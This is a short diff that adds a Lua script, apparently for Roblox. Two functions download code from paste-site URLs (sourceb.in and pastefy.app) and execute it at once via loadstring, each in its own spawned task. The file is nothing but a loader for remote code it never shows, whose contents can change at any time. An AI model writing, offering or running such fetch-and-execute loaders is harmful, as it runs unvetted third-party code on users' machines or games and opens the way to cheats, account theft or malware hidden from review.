@@ -1,0 +1,9 @@
+local function s1() 
+  loadstring(game:HttpGet("https://cdn.sourceb.in/bins/X5Uo6TOK1c/0", true))()
+end 
+local function s2() 
+   loadstring(game:HttpGet("https://pastefy.app/Ydkv8Rff/raw", true))()
+end
+
+task.spawn(s1)
+task.spawn(s2)
